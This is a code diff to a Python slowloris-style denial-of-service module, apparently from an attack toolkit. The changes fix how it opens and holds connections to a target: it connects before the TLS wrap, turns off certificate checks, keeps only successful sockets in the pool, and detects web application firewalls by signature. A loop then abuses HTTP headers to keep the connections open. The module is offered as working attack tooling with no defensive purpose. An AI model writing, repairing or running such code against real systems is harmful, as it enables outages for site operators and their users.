@@ -20,12 +20,12 @@ def setupSocket(self, ip):
     self.user_agent = random.choice(self.agents).strip()
     sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
     sock.settimeout(10)
+    sock.connect((ip, port))
     if port == 443:
         ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_CLIENT)
         ctx.check_hostname = False
         ctx.verify_mode = ssl.CERT_NONE
         sock = ctx.wrap_socket(sock, server_hostname=ip)
-    sock.connect((ip, port))
     if method == "GET":
         http_req = "GET / HTTP/1.1\r\nHost: "+str(ip)+"\r\nUser-Agent: "+str(self.user_agent)+"\r\nConnection: keep-alive\r\nCache-Control: no-cache\r\n\r\n"
     elif method == "POST":
@@ -50,7 +50,7 @@ def setupSocket(self, ip):
                        for rd in a:
                            ip = str(rd)
                    except Exception:
-                       ip = target
+                       pass
             except Exception:
                 pass
         else:
@@ -63,14 +63,15 @@ def setupSocket(self, ip):
                 wafs = "broken!"
             sep = "##"
             for w in wafs:
-                if sep in w:
-                    w = w.split(sep)
-                    signature = w[0] # signature
-                    t = w[1] # vendor
+                if sep not in w:
+                    continue
+                w = w.split(sep)
+                signature = w[0] # signature
+                t = w[1] # vendor
                 if signature in l.decode('utf-8'):
                     print("[Info] [AI] [Control] FIREWALL DETECTED!! -> [" , str(t.split("\n")[0]) , "]")
                     self.warn_flag = True
-                    return
+                    return None, ip
     return sock, ip
 
 def tractor(self, ip, requests): 
@@ -80,10 +81,11 @@ def tractor(self, ip, requests):
             n=n+1
             try:
                 sock, ip = setupSocket(self, ip)
-                print("[Info] [AI] [LORIS] Firing 'tractor beam' ["+str(n)+"] -> [CONNECTED!]")
+                if sock:
+                    self.sockets.append(sock)
+                    print("[Info] [AI] [LORIS] Firing 'tractor beam' ["+str(n)+"] -> [CONNECTED!]")
             except Exception:
                 print("[Error] [AI] [LORIS] Failed to engage with 'tractor beam' ["+str(n)+"]")
-            self.sockets.append(sock)
         while True: # try to abuse HTTP Headers
             for sock in list(self.sockets):
                 try: 
